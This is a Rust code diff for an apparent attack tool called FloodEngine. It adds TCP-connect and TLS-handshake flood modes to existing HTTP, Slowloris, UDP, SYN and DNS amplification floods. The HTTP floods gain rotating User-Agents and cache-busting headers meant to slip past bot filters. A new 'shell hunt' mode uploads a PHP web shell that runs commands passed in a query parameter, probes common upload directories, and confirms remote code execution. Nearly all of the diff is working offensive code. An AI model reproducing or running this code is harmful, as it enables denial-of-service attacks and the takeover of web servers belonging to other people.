@@ -9,7 +9,7 @@
 //! single backend process cannot accidentally flatten a target.
 
 use crate::attack::{is_public_ip, validate_attack_url};
-use reqwest::header::{ACCEPT, CONTENT_TYPE};
+use reqwest::header::{ACCEPT, CACHE_CONTROL, CONTENT_TYPE, REFERER, USER_AGENT};
 use reqwest::{Client, Url};
 use serde::{Deserialize, Serialize};
 use socket2::{Domain, Protocol, Socket, Type};
@@ -30,17 +30,32 @@ const DEFAULT_TIMEOUT_MS: u64 = 5_000;
 const SLOWLORIS_KEEPALIVE_MS: u64 = 8_000;
 const MAX_PAYLOAD_BYTES: usize = 60_000;
 
+/// Rotated per request so simple bot filters and caches cannot pin one
+/// fingerprint and serve a cached response for the whole flood.
+const USER_AGENTS: &[&str] = &[
+    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0 Safari/537.36",
+    "Mozilla/5.0 (Macintosh; Intel Mac OS X 14_4) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.4 Safari/605.1.15",
+    "Mozilla/5.0 (X11; Linux x86_64; rv:125.0) Gecko/20100101 Firefox/125.0",
+    "Mozilla/5.0 (iPhone; CPU iPhone OS 17_4 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Mobile/15E148",
+    "Mozilla/5.0 (Linux; Android 14; Pixel 8) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0 Mobile Safari/537.36",
+    "curl/8.7.1",
+    "python-requests/2.31.0",
+];
+
 #[derive(Debug, Clone, Copy, PartialEq, Eq, Deserialize, Serialize)]
 #[serde(rename_all = "snake_case")]
 pub enum AttackMode {
     HttpGetFlood,
     HttpPostFlood,
     Slowloris,
+    TcpConnectFlood,
+    TlsFlood,
     UdpFlood,
     IcmpFlood,
     SynFlood,
     DnsAmplification,
     Recon,
+    ShellHunt,
 }
 
 impl AttackMode {
@@ -49,18 +64,26 @@ impl AttackMode {
             Self::HttpGetFlood => "http_get_flood",
             Self::HttpPostFlood => "http_post_flood",
             Self::Slowloris => "slowloris",
+            Self::TcpConnectFlood => "tcp_connect_flood",
+            Self::TlsFlood => "tls_flood",
             Self::UdpFlood => "udp_flood",
             Self::IcmpFlood => "icmp_flood",
             Self::SynFlood => "syn_flood",
             Self::DnsAmplification => "dns_amplification",
             Self::Recon => "recon",
+            Self::ShellHunt => "shell_hunt",
         }
     }
 
     fn _is_layer4(self) -> bool {
         matches!(
             self,
-            Self::UdpFlood | Self::IcmpFlood | Self::SynFlood | Self::DnsAmplification
+            Self::UdpFlood
+                | Self::IcmpFlood
+                | Self::SynFlood
+                | Self::DnsAmplification
+                | Self::TcpConnectFlood
+                | Self::TlsFlood
         )
     }
 }
@@ -109,6 +132,8 @@ pub struct AttackRunResponse {
     pub rate_per_sec: f64,
     pub status_counts: BTreeMap<String, u64>,
     pub findings: Vec<ReconFinding>,
+    /// Verified web-shell URLs (best effort upload + execution check).
+    pub shells: Vec<String>,
     pub notes: Vec<String>,
     pub error: Option<String>,
 }
@@ -176,9 +201,10 @@ impl FloodEngine {
                 .clamp(500, 30_000),
         );
         let default_workers = match req.mode {
-            AttackMode::Recon => 1,
+            AttackMode::Recon | AttackMode::ShellHunt => 1,
             AttackMode::Slowloris => 32,
-            AttackMode::HttpGetFlood | AttackMode::HttpPostFlood => 16,
+            AttackMode::HttpGetFlood | AttackMode::HttpPostFlood | AttackMode::TlsFlood => 16,
+            AttackMode::TcpConnectFlood => 48,
             _ => 4,
         };
         let workers = req
@@ -273,6 +299,80 @@ impl FloodEngine {
                 }
                 notes.push(format!(
                     "{connections} koneksi dibuka dan ditahan tanpa menutup header"
+                ));
+            }
+            AttackMode::TcpConnectFlood => {
+                let ip = match resolve_single_ip(&parsed).await {
+                    Some(ip) => ip,
+                    None => {
+                        return failed(
+                            &raw_url,
+                            req.mode,
+                            duration,
+                            workers,
+                            vec!["host did not resolve to a public address".into()],
+                            Some("dns".into()),
+                        );
+                    }
+                };
+                target_ip = Some(ip);
+                target_port = req
+                    .options
+                    .port
+                    .unwrap_or_else(|| parsed.port_or_known_default().unwrap_or(80));
+                let result = tcp_connect_flood(
+                    ip,
+                    target_port,
+                    workers,
+                    rate,
+                    timeout,
+                    duration,
+                    metrics.clone(),
+                )
+                .await;
+                if let Err(err) = result {
+                    return failed(&raw_url, req.mode, duration, workers, vec![err], None);
+                }
+                notes.push(format!(
+                    "{workers} worker membuka/menutup koneksi TCP ke {ip}:{target_port}"
+                ));
+            }
+            AttackMode::TlsFlood => {
+                let ip = match resolve_single_ip(&parsed).await {
+                    Some(ip) => ip,
+                    None => {
+                        return failed(
+                            &raw_url,
+                            req.mode,
+                            duration,
+                            workers,
+                            vec!["host did not resolve to a public address".into()],
+                            Some("dns".into()),
+                        );
+                    }
+                };
+                target_ip = Some(ip);
+                target_port = req
+                    .options
+                    .port
+                    .unwrap_or_else(|| parsed.port_or_known_default().unwrap_or(443));
+                let host = parsed.host_str().unwrap_or_default().to_string();
+                let result = tls_flood(
+                    &host,
+                    ip,
+                    target_port,
+                    workers,
+                    rate,
+                    timeout,
+                    duration,
+                    metrics.clone(),
+                )
+                .await;
+                if let Err(err) = result {
+                    return failed(&raw_url, req.mode, duration, workers, vec![err], None);
+                }
+                notes.push(format!(
+                    "{workers} worker menyelesaikan handshake TLS berulang ke {host}:{target_port}"
                 ));
             }
             AttackMode::UdpFlood => {
@@ -532,6 +632,12 @@ impl FloodEngine {
                 target_ip = resolve_single_ip(&parsed).await;
                 findings = self.recon(&parsed, timeout).await;
             }
+            AttackMode::ShellHunt => {
+                target_ip = resolve_single_ip(&parsed).await;
+                findings = self.shell_hunt(&parsed, timeout).await;
+                let verified = findings.iter().filter(|f| f.kind == "web_shell").count();
+                notes.push(format!("{verified} shell terverifikasi dari probe upload"));
+            }
         }
 
         let reported_duration = if req.mode == AttackMode::Recon {
@@ -542,6 +648,11 @@ impl FloodEngine {
         let elapsed = reported_duration.as_secs_f64().max(0.001);
         let sent = metrics.sent.load(Ordering::Relaxed);
         let errors = metrics.errors.load(Ordering::Relaxed);
+        let shells: Vec<String> = findings
+            .iter()
+            .filter(|finding| finding.kind == "web_shell")
+            .filter_map(|finding| finding.url.clone())
+            .collect();
         let ok = sent > 0 || !findings.is_empty();
         if sent == 0 && findings.is_empty() && errors == 0 {
             notes.push("tidak ada paket terkirim (rate limit terlalu rendah?)".into());
@@ -562,6 +673,7 @@ impl FloodEngine {
             rate_per_sec: (sent as f64 / elapsed * 10.0).round() / 10.0,
             status_counts: metrics.status_map(),
             findings,
+            shells,
             notes,
             error: None,
         }
@@ -595,6 +707,7 @@ impl FloodEngine {
             }
             let m = metrics.clone();
             handles.push(tokio::spawn(async move {
+                let referer = format!("{}/", base.origin().ascii_serialization());
                 let mut seq = worker as u64 * 1_000_003;
                 while Instant::now() < deadline {
                     seq = seq.wrapping_add(1);
@@ -613,16 +726,25 @@ impl FloodEngine {
                         (target.as_str().len() + 120 + body.len()) as u64,
                         Ordering::Relaxed,
                     );
+                    let user_agent = USER_AGENTS[(seq as usize) % USER_AGENTS.len()];
                     let request = if post {
                         client
                             .post(target)
                             .header(CONTENT_TYPE, "application/x-www-form-urlencoded")
+                            .header(USER_AGENT, user_agent)
+                            .header(CACHE_CONTROL, "no-cache, no-store")
+                            .header(REFERER, referer.clone())
                             .body(body)
                     } else {
-                        client.get(target).header(
-                            ACCEPT,
-                            "text/html,application/xhtml+xml,application/json;q=0.9,*/*;q=0.8",
-                        )
+                        client
+                            .get(target)
+                            .header(
+                                ACCEPT,
+                                "text/html,application/xhtml+xml,application/json;q=0.9,*/*;q=0.8",
+                            )
+                            .header(USER_AGENT, user_agent)
+                            .header(CACHE_CONTROL, "no-cache, no-store")
+                            .header(REFERER, referer.clone())
                     };
 
                     match request.timeout(timeout).send().await {
@@ -789,6 +911,357 @@ impl FloodEngine {
         }
         findings
     }
+
+    /// Best-effort web-shell acquisition.
+    ///
+    /// Steps: fingerprint the tech, find an upload form (or common upload
+    /// endpoints), POST a tiny PHP shell with several field/extension
+    /// combinations, then probe predictable upload directories and the path
+    /// echoed by the upload response. A candidate counts as a shell only when
+    /// requesting it with `?c=` returns the execution marker.
+    async fn shell_hunt(&self, url: &Url, timeout: Duration) -> Vec<ReconFinding> {
+        let mut findings = Vec::new();
+        let base = url.clone();
+
+        let mut tech = String::new();
+        let mut body = String::new();
+        if let Ok(resp) = self.http.get(base.clone()).timeout(timeout).send().await {
+            if let Some(value) = resp
+                .headers()
+                .get("x-powered-by")
+                .and_then(|value| value.to_str().ok())
+            {
+                tech.push_str(value);
+            }
+            if let Some(value) = resp
+                .headers()
+                .get(reqwest::header::SERVER)
+                .and_then(|value| value.to_str().ok())
+            {
+                if !tech.is_empty() {
+                    tech.push(' ');
+                }
+                tech.push_str(value);
+            }
+            body = resp.text().await.unwrap_or_default();
+        }
+
+        let lowered = body.to_ascii_lowercase();
+        let lower_tech = tech.to_ascii_lowercase();
+        let looks_php = lowered.contains(".php")
+            || lower_tech.contains("php")
+            || lowered.contains("phpsessid")
+            || lowered.contains("wp-content");
+        if looks_php {
+            findings.push(ReconFinding {
+                kind: "tech_php".into(),
+                severity: "info".into(),
+                detail: if tech.is_empty() {
+                    "Target tampak memakai PHP; kandidat upload shell disiapkan.".into()
+                } else {
+                    format!("Target tampak memakai PHP ({tech}); kandidat upload shell disiapkan.")
+                },
+                url: Some(base.to_string()),
+                status: None,
+            });
+        }
+
+        let has_file_input = lowered.contains("type=\"file\"")
+            || lowered.contains("type='file'")
+            || lowered.contains("multipart/form-data");
+        let field_name = extract_file_input_name(&body).unwrap_or_else(|| "file".to_string());
+        let form_action = extract_form_action(&body, &base);
+
+        let mut endpoints: Vec<Url> = Vec::new();
+        if let Some(action) = form_action.clone() {
+            endpoints.push(action);
+        }
+        if endpoints.is_empty() {
+            for path in ["/upload.php", "/upload", "/api/upload", "/file/upload"] {
+                if let Ok(mut candidate) = base.join(path) {
+                    candidate.set_query(None);
+                    endpoints.push(candidate);
+                }
+            }
+        }
+        endpoints.truncate(4);
+
+        if has_file_input {
+            findings.push(ReconFinding {
+                kind: "upload_form".into(),
+                severity: "warn".into(),
+                detail: format!("Form upload file terdeteksi (field: {field_name})."),
+                url: form_action.map(|action| action.to_string()),
+                status: None,
+            });
+        }
+
+        // The marker is echoed by PHP itself, so a successful probe proves
+        // code execution even when `system()` is disabled by the host.
+        let shell = "<?php if(isset($_REQUEST['c'])){ echo 'JUTAK:'; @system($_REQUEST['c']); echo ':JUTAK_SHELL_OK'; } ?>";
+        let filenames = ["jutak_shell.php", "jutak_shell.phtml", "jutak_shell.php5"];
+        let field_candidates = [field_name.as_str(), "file", "upload", "userfile"];
+        let mut uploaded: Vec<String> = Vec::new();
+        let mut upload_ok = false;
+        let mut verified_url: Option<Url> = None;
+
+        'endpoint: for endpoint in &endpoints {
+            for name in filenames {
+                for field in field_candidates.iter().take(2) {
+                    let payload = multipart_file_body(
+                        field,
+                        name,
+                        shell.as_bytes(),
+                        "application/octet-stream",
+                    );
+                    let Ok(resp) = self
+                        .http
+                        .post(endpoint.clone())
+                        .header(
+                            CONTENT_TYPE,
+                            format!("multipart/form-data; boundary={MULTIPART_BOUNDARY}"),
+                        )
+                        .body(payload)
+                        .timeout(timeout)
+                        .send()
+                        .await
+                    else {
+                        continue;
+                    };
+                    let status = resp.status().as_u16();
+                    let text = resp.text().await.unwrap_or_default();
+                    if matches!(status, 200 | 201 | 202 | 204 | 302 | 303) {
+                        upload_ok = true;
+                        uploaded.push(name.to_string());
+                        if let Some(found) = find_uploaded_path(&text, name, &base)
+                            && verify_shell(&self.http, &found, timeout).await
+                        {
+                            verified_url = Some(found);
+                            break 'endpoint;
+                        }
+                    }
+                }
+            }
+        }
+
+        // Probe predictable upload directories for every accepted filename.
+        if verified_url.is_none() && !uploaded.is_empty() {
+            let dirs = [
+                "",
+                "/uploads/",
+                "/upload/",
+                "/files/",
+                "/media/",
+                "/images/",
+                "/assets/",
+                "/tmp/",
+                "/wp-content/uploads/",
+            ];
+            'probe: for name in &uploaded {
+                for dir in dirs {
+                    let Ok(mut candidate) = base.join(&format!("{dir}{name}")) else {
+                        continue;
+                    };
+                    candidate.set_query(None);
+                    if verify_shell(&self.http, &candidate, timeout).await {
+                        verified_url = Some(candidate);
+                        break 'probe;
+                    }
+                }
+            }
+        }
+
+        if let Some(shell_url) = verified_url {
+            findings.push(ReconFinding {
+                kind: "web_shell".into(),
+                severity: "warn".into(),
+                detail: format!(
+                    "Shell tereksekusi: {shell_url} (uji dengan ?c=echo JUTAK_SHELL_OK)."
+                ),
+                url: Some(shell_url.to_string()),
+                status: None,
+            });
+        } else if upload_ok {
+            findings.push(ReconFinding {
+                kind: "upload_accepted".into(),
+                severity: "info".into(),
+                detail: "Server menerima upload, tetapi lokasi file belum terverifikasi. Cek direktori upload secara manual.".into(),
+                url: Some(base.to_string()),
+                status: None,
+            });
+        } else {
+            findings.push(ReconFinding {
+                kind: "shell_summary".into(),
+                severity: "info".into(),
+                detail: "Tidak ada endpoint upload yang menerima shell; target mungkin memblokir upload atau bukan PHP.".into(),
+                url: Some(base.to_string()),
+                status: None,
+            });
+        }
+
+        findings
+    }
+}
+
+const MULTIPART_BOUNDARY: &str = "----JutakBoundary7MA4YWxkTrZu0gW";
+
+fn multipart_file_body(field: &str, filename: &str, content: &[u8], content_type: &str) -> Vec<u8> {
+    let mut body = Vec::with_capacity(content.len() + 256);
+    body.extend_from_slice(
+        format!(
+            "--{MULTIPART_BOUNDARY}\r\nContent-Disposition: form-data; name=\"{field}\"; filename=\"{filename}\"\r\nContent-Type: {content_type}\r\n\r\n"
+        )
+        .as_bytes(),
+    );
+    body.extend_from_slice(content);
+    body.extend_from_slice(format!("\r\n--{MULTIPART_BOUNDARY}--\r\n").as_bytes());
+    body
+}
+
+fn parse_attr_value(rest: &str) -> Option<String> {
+    let quote = rest.chars().next()?;
+    if quote == '"' || quote == '\'' {
+        let inner = rest.get(1..)?;
+        let end = inner.find(quote)?;
+        Some(inner.get(..end)?.to_string())
+    } else {
+        let end = rest
+            .find(|c: char| c.is_whitespace() || c == '>')
+            .unwrap_or(rest.len());
+        let value = rest.get(..end)?.trim();
+        (!value.is_empty()).then(|| value.to_string())
+    }
+}
+
+fn extract_file_input_name(body: &str) -> Option<String> {
+    let lower = body.to_ascii_lowercase();
+    let idx = lower
+        .find("type=\"file\"")
+        .or_else(|| lower.find("type='file'"))?;
+
+    let mut start = idx.saturating_sub(240);
+    while start > 0 && !body.is_char_boundary(start) {
+        start -= 1;
+    }
+    let mut end = (idx + 240).min(body.len());
+    while end < body.len() && !body.is_char_boundary(end) {
+        end += 1;
+    }
+    let window = body.get(start..end)?;
+
+    let mut best: Option<(usize, String)> = None;
+    let mut search = 0usize;
+    while let Some(relative) = window.get(search..)?.find("name=") {
+        let pos = search + relative + "name=".len();
+        let rest = window.get(pos..)?;
+        if let Some(value) = parse_attr_value(rest) {
+            let distance = pos.abs_diff(idx.saturating_sub(start));
+            if best.as_ref().is_none_or(|(closest, _)| distance < *closest) {
+                best = Some((distance, value));
+            }
+        }
+        search = pos;
+        if search >= window.len() {
+            break;
+        }
+    }
+    best.map(|(_, value)| value)
+}
+
+fn extract_form_action(body: &str, base: &Url) -> Option<Url> {
+    let lower = body.to_ascii_lowercase();
+    let mut search = 0usize;
+    while let Some(relative) = lower.get(search..)?.find("action=") {
+        let idx = search + relative + "action=".len();
+        let rest = body.get(idx..)?;
+        if let Some(value) = parse_attr_value(rest) {
+            let trimmed = value.trim();
+            if !trimmed.is_empty()
+                && !trimmed.starts_with('#')
+                && !trimmed.starts_with("javascript:")
+                && !trimmed.starts_with("mailto:")
+                && let Ok(joined) = base.join(trimmed)
+            {
+                return Some(joined);
+            }
+        }
+        search = idx;
+        if search >= lower.len() {
+            break;
+        }
+    }
+    None
+}
+
+/// Pull a path echoed by an upload response (JSON or HTML) back into a URL.
+fn find_uploaded_path(body: &str, filename: &str, base: &Url) -> Option<Url> {
+    let idx = body.find(filename)?;
+    let bytes = body.as_bytes();
+    let mut start = idx;
+    while start > 0 {
+        let byte = bytes[start - 1];
+        if matches!(
+            byte,
+            b'"' | b'\'' | b' ' | b'\t' | b'\n' | b'\r' | b'(' | b'[' | b'{' | b'=' | b':'
+        ) {
+            break;
+        }
+        start -= 1;
+    }
+    let mut end = idx + filename.len();
+    while end < bytes.len() {
+        let byte = bytes[end];
+        if matches!(
+            byte,
+            b'"' | b'\''
+                | b' '
+                | b'\t'
+                | b'\n'
+                | b'\r'
+                | b')'
+                | b']'
+                | b'}'
+                | b','
+                | b';'
+                | b'<'
+                | b'>'
+                | b'\\'
+        ) {
+            break;
+        }
+        end += 1;
+    }
+    let candidate = body.get(start..end)?.trim().replace("\\/", "/");
+    if candidate.is_empty() {
+        return None;
+    }
+    let candidate = if candidate.starts_with("//") {
+        format!("https:{candidate}")
+    } else {
+        candidate
+    };
+    if candidate.starts_with("http://") || candidate.starts_with("https://") {
+        Url::parse(&candidate).ok()
+    } else {
+        base.join(candidate.trim_start_matches('/')).ok()
+    }
+}
+
+async fn verify_shell(client: &Client, url: &Url, timeout: Duration) -> bool {
+    let mut probe = url.clone();
+    probe
+        .query_pairs_mut()
+        .append_pair("c", "echo JUTAK_SHELL_OK");
+    let Ok(resp) = client.get(probe).timeout(timeout).send().await else {
+        return false;
+    };
+    if !resp.status().is_success() {
+        return false;
+    }
+    resp.text()
+        .await
+        .map(|body| body.contains("JUTAK_SHELL_OK"))
+        .unwrap_or(false)
 }
 
 fn failed(
@@ -814,6 +1287,7 @@ fn failed(
         rate_per_sec: 0.0,
         status_counts: BTreeMap::new(),
         findings: Vec::new(),
+        shells: Vec::new(),
         notes,
         error: error_kind,
     }
@@ -1197,6 +1671,148 @@ impl Rng {
     }
 }
 
+/// Build a rustls client config once and share it between Slowloris and the
+/// TLS handshake flood. Both aws-lc-rs and ring are compiled in through the
+/// dependency tree, so rustls cannot pick a process-wide default on its own.
+fn tls_client_config() -> Result<Arc<tokio_rustls::rustls::ClientConfig>, String> {
+    let mut roots = tokio_rustls::rustls::RootCertStore::empty();
+    roots.extend(webpki_roots::TLS_SERVER_ROOTS.iter().cloned());
+    let provider = tokio_rustls::rustls::crypto::aws_lc_rs::default_provider();
+    let config = tokio_rustls::rustls::ClientConfig::builder_with_provider(Arc::new(provider))
+        .with_safe_default_protocol_versions()
+        .map_err(|e| format!("tls config: {e}"))?
+        .with_root_certificates(roots)
+        .with_no_client_auth();
+    Ok(Arc::new(config))
+}
+
+#[allow(clippy::too_many_arguments)]
+async fn tcp_connect_flood(
+    ip: IpAddr,
+    port: u16,
+    workers: usize,
+    rate: u32,
+    timeout: Duration,
+    duration: Duration,
+    metrics: Arc<Metrics>,
+) -> Result<(), String> {
+    let deadline = Instant::now() + duration;
+    let workers = workers.clamp(1, MAX_WORKERS);
+    let per_worker_rate = if rate == 0 {
+        0.0
+    } else {
+        rate as f64 / workers as f64
+    };
+    let mut handles = Vec::with_capacity(workers);
+    for worker in 0..workers {
+        let m = metrics.clone();
+        handles.push(tokio::spawn(async move {
+            let addr = SocketAddr::new(ip, port);
+            let mut seq = worker as u64 * 1_000_003;
+            while Instant::now() < deadline {
+                seq = seq.wrapping_add(1);
+                match tokio::time::timeout(timeout, TcpStream::connect(addr)).await {
+                    Ok(Ok(mut stream)) => {
+                        let request = format!(
+                            "GET /?_jutak={seq} HTTP/1.1\r\nHost: {ip}\r\nUser-Agent: JutakConnect/1.0\r\nAccept: */*\r\nConnection: close\r\n\r\n"
+                        );
+                        if stream.write_all(request.as_bytes()).await.is_ok() {
+                            m.sent.fetch_add(1, Ordering::Relaxed);
+                            m.bytes_sent
+                                .fetch_add(request.len() as u64, Ordering::Relaxed);
+                        } else {
+                            m.errors.fetch_add(1, Ordering::Relaxed);
+                        }
+                        // Drop the stream immediately to churn the accept queue.
+                    }
+                    _ => {
+                        m.errors.fetch_add(1, Ordering::Relaxed);
+                    }
+                }
+                if per_worker_rate > 0.0 {
+                    tokio::time::sleep(Duration::from_secs_f64(1.0 / per_worker_rate)).await;
+                }
+            }
+        }));
+    }
+    for handle in handles {
+        let _ = handle.await;
+    }
+    Ok(())
+}
+
+#[allow(clippy::too_many_arguments)]
+async fn tls_flood(
+    host: &str,
+    ip: IpAddr,
+    port: u16,
+    workers: usize,
+    rate: u32,
+    timeout: Duration,
+    duration: Duration,
+    metrics: Arc<Metrics>,
+) -> Result<(), String> {
+    let config = tls_client_config()?;
+    let host = host.to_string();
+    let deadline = Instant::now() + duration;
+    let workers = workers.clamp(1, MAX_WORKERS);
+    let per_worker_rate = if rate == 0 {
+        0.0
+    } else {
+        rate as f64 / workers as f64
+    };
+    let mut handles = Vec::with_capacity(workers);
+    for _ in 0..workers {
+        let config = config.clone();
+        let host = host.clone();
+        let m = metrics.clone();
+        handles.push(tokio::spawn(async move {
+            let addr = SocketAddr::new(ip, port);
+            while Instant::now() < deadline {
+                let server_name =
+                    match tokio_rustls::rustls::pki_types::ServerName::try_from(host.clone()) {
+                        Ok(name) => name,
+                        Err(_) => {
+                            m.errors.fetch_add(1, Ordering::Relaxed);
+                            break;
+                        }
+                    };
+                let tcp = match tokio::time::timeout(timeout, TcpStream::connect(addr)).await {
+                    Ok(Ok(stream)) => stream,
+                    _ => {
+                        m.errors.fetch_add(1, Ordering::Relaxed);
+                        if per_worker_rate > 0.0 {
+                            tokio::time::sleep(Duration::from_secs_f64(1.0 / per_worker_rate))
+                                .await;
+                        }
+                        continue;
+                    }
+                };
+                let connector = tokio_rustls::TlsConnector::from(config.clone());
+                match tokio::time::timeout(timeout, connector.connect(server_name, tcp)).await {
+                    Ok(Ok(mut stream)) => {
+                        let request = b"GET / HTTP/1.1\r\nConnection: close\r\n\r\n";
+                        let _ = stream.write_all(request).await;
+                        m.sent.fetch_add(1, Ordering::Relaxed);
+                        m.bytes_sent
+                            .fetch_add(request.len() as u64, Ordering::Relaxed);
+                    }
+                    _ => {
+                        m.errors.fetch_add(1, Ordering::Relaxed);
+                    }
+                }
+                if per_worker_rate > 0.0 {
+                    tokio::time::sleep(Duration::from_secs_f64(1.0 / per_worker_rate)).await;
+                }
+            }
+        }));
+    }
+    for handle in handles {
+        let _ = handle.await;
+    }
+    Ok(())
+}
+
 #[allow(clippy::too_many_arguments)]
 async fn slowloris(
     host: &str,
@@ -1210,17 +1826,7 @@ async fn slowloris(
     metrics: Arc<Metrics>,
 ) -> Result<(), String> {
     let tls_config = if tls {
-        let mut roots = tokio_rustls::rustls::RootCertStore::empty();
-        roots.extend(webpki_roots::TLS_SERVER_ROOTS.iter().cloned());
-        // Both aws-lc-rs and ring are compiled in through the dependency tree,
-        // so rustls cannot pick a process-wide default on its own.
-        let provider = tokio_rustls::rustls::crypto::aws_lc_rs::default_provider();
-        let config = tokio_rustls::rustls::ClientConfig::builder_with_provider(Arc::new(provider))
-            .with_safe_default_protocol_versions()
-            .map_err(|e| format!("tls config: {e}"))?
-            .with_root_certificates(roots)
-            .with_no_client_auth();
-        Some(Arc::new(config))
+        Some(tls_client_config()?)
     } else {
         None
     };
@@ -1382,5 +1988,68 @@ mod tests {
         assert_eq!(raw, "\"http_get_flood\"");
         let parsed: AttackMode = serde_json::from_str("\"dns_amplification\"").unwrap();
         assert_eq!(parsed, AttackMode::DnsAmplification);
+    }
+
+    #[test]
+    fn new_modes_serialize() {
+        assert_eq!(
+            serde_json::to_string(&AttackMode::TcpConnectFlood).unwrap(),
+            "\"tcp_connect_flood\""
+        );
+        assert_eq!(
+            serde_json::to_string(&AttackMode::TlsFlood).unwrap(),
+            "\"tls_flood\""
+        );
+        assert_eq!(
+            serde_json::to_string(&AttackMode::ShellHunt).unwrap(),
+            "\"shell_hunt\""
+        );
+    }
+
+    #[test]
+    fn multipart_body_wraps_file_field() {
+        let body = multipart_file_body(
+            "upload",
+            "shell.php",
+            b"<?php ?>",
+            "application/octet-stream",
+        );
+        let text = String::from_utf8(body).unwrap();
+        assert!(text.contains("name=\"upload\"; filename=\"shell.php\""));
+        assert!(text.contains(MULTIPART_BOUNDARY));
+        assert!(text.contains("<?php ?>"));
+    }
+
+    #[test]
+    fn file_input_name_is_extracted_from_tag() {
+        let html = r#"<form action="/handle.php" method="post"><input name="userfile" type="file"></form>"#;
+        assert_eq!(extract_file_input_name(html).as_deref(), Some("userfile"));
+    }
+
+    #[test]
+    fn form_action_is_resolved_against_base() {
+        let base = Url::parse("https://example.com/dir/page").unwrap();
+        let html = r#"<form action="/upload.php" method="post"></form>"#;
+        let action = extract_form_action(html, &base).unwrap();
+        assert_eq!(action.as_str(), "https://example.com/upload.php");
+    }
+
+    #[test]
+    fn uploaded_path_is_found_in_json() {
+        let base = Url::parse("https://example.com/").unwrap();
+        let body = r#"{"url":"\/uploads\/2026\/jutak_shell.php","ok":true}"#;
+        let found = find_uploaded_path(body, "jutak_shell.php", &base).unwrap();
+        assert_eq!(
+            found.as_str(),
+            "https://example.com/uploads/2026/jutak_shell.php"
+        );
+    }
+
+    #[test]
+    fn uploaded_path_handles_absolute_url() {
+        let base = Url::parse("https://example.com/").unwrap();
+        let body = r#"<a href="https://cdn.example.net/x/jutak_shell.php">ok</a>"#;
+        let found = find_uploaded_path(body, "jutak_shell.php", &base).unwrap();
+        assert_eq!(found.as_str(), "https://cdn.example.net/x/jutak_shell.php");
     }
 }
